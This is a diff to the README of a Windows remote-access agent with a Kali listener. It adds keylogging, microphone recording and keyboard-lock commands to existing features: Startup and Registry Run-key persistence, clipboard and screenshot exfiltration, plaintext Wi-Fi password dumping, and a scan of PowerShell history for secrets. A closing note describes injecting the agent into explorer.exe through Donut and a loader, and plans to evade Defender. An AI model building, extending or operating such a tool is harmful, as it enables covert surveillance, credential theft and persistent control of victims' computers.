@@ -34,16 +34,16 @@ Required libraries:
 
 -lgdi32: Screen capture / GDI (screenshot command)
 
--luser32: Clipboard & MessageBox APIs (getclipboard, popup)
+-luser32: Clipboard, MessageBox, keyboard hooks, wallpaper (getclipboard, popup, lockkeys, keylogger, wallpaper)
 
--ladvapi32: Registry APIs (rg_persist command)
+-ladvapi32: Registry APIs (rg_persist)
+
+-lwinmm: MCI audio recording (record)
 
 -static: Standalone executable with no external MinGW DLL dependencies
 
--lwinmm: needed for record library
-
 ## 🎧 Step 3: Start the Custom Listener (Kali)
-Do not use raw nc if you plan to use screenshot (binary BMP transfer will corrupt the terminal). Use the included listener.py:
+Do not use raw nc if you plan to use screenshot or record (binary file transfers will corrupt the terminal). Use the included listener.py:
 
 ```bash
 python3 listener.py
@@ -67,44 +67,36 @@ If Windows Firewall prompts, allow private network access. Once connected, Kali 
 ## 💻 Step 5: Command Reference
 Standard Windows commands (whoami, dir, type, tasklist, etc.) work as a normal reverse shell.
 
-Custom Commands
+Custom Commands:
 
 + Command	Description	Example
-
 + sysinfo	Hostname, username, domain, Windows build (Win10/11), admin status	sysinfo
-
 + getip	Lists local IPv4 addresses	getip
-
 + persist	Copies client.exe to %APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup	persist
-
 + rg_persist	Adds a Registry Run key (HKCU\...\Run) pointing to the current binary	rg_persist
-
 + popup <msg>	Spawns a MessageBox on the target	popup hello from C2
-
-+ popflood <msg> <count>	Spawns count popups at random screen coordinates (cap count around 20–50 to avoid thread exhaustion)	popflood test 15
-
++ popflood <msg> <count>	Spawns count popups at random screen coordinates (cap count around 20–50)	popflood test 15
 + download <url> <dest>	Downloads a file from a URL to target disk	download https://example.com/robots.txt test.txt
-
-+ screenshot [path]	Captures the screen, writes a BMP (default screen.bmp), and streams it back to listener.py on Kali	screenshot or screenshot C:\temp\out.bmp
-
++ screenshot [path]	Captures the screen, writes a BMP (default screen.bmp), streams it back to Kali	screenshot or screenshot C:\temp\out.bmp
 + getclipboard	Reads the current Windows clipboard text and sends it to Kali	getclipboard
-
 + kill <pid>	Terminates the process with the given PID (checks ERROR_ACCESS_DENIED / invalid PID)	kill 28708
-
 + wifi	Lists saved Wi-Fi profiles (SSID) and plaintext PSKs via netsh wlan show profile ... key=clear	wifi
-
-+ histenum	Scans PowerShell PSReadLine history (%APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt) for sensitive keywords and sends matched lines	histenum
-
++ histenum	Scans PowerShell PSReadLine history for sensitive keywords and sends matched lines	histenum
++ wallpaper <path>	Sets the target desktop wallpaper to an image file (absolute path or relative to cwd)	wallpaper C:\Windows\Web\Wallpaper\Windows\img0.jpg
++ record <sec>	Records audio from the default microphone (1–60s) and streams the WAV back to Kali	record 5
++ lockkeys <sec>	Blocks all keyboard input on the target for N seconds (1–300); mouse still works, Ctrl+Alt+Del cannot be blocked	lockkeys 10
++ keylogger <sec>	Captures keystrokes for N seconds (1–300) and sends the buffer to Kali; keys still work normally	keylogger 10
 + show cmd	Prints the command panel again	show cmd
-
 + exit	Closes the socket and exits the agent	exit
 
-## 📸 Viewing Exfiltrated Screenshots (Kali)
-When you run screenshot, listener.py saves the transferred BMP in your current directory:
+
+## 📸 Viewing Exfiltrated Files (Kali)
+When you run screenshot or record, listener.py saves the transferred file in your current directory:
 
 ```bash
-ls -lh screen.bmp
+ls -lh screen.bmp rec.wav
 xdg-open screen.bmp
+aplay rec.wav
 ```
 
 ## 🧪 Testing Examples
@@ -135,6 +127,26 @@ PowerShell history scan:
 Run a few commands in PowerShell first so the history file gets written
 
 On Kali C2: histenum
+
+Wallpaper:
+
+On Kali C2: wallpaper C:\Windows\Web\Wallpaper\Windows\img0.jpg
+
+Audio recording:
+
+Enable Settings → Privacy & security → Microphone → "Let desktop apps access your microphone"
+
+On Kali C2: record 5
+
+On Kali: aplay rec.wav
+
+Lock keys / keylogger:
+
+On Kali C2: lockkeys 10 → focus a native Windows window and try typing (blocked for 10s)
+
+On Kali C2: keylogger 10 → type in Notepad → wait 10s → captured buffer arrives on Kali
+
+Note: VirtualBox guest input may bypass WH_KEYBOARD_LL — test against native Windows apps.
 
 ## ⚠️ Stage 2 Note (Loader / Donut)
 The standalone .exe runs cleanly when tested directly against Defender. When weaponized through Donut + the C Loader (VirtualAllocEx + CreateRemoteThread into explorer.exe), Defender's behavioral engine flags the injection/PE-mapping behavior. Evasion upgrades (APC injection / direct syscalls / removing Donut bypass flags) are part of the next stage.
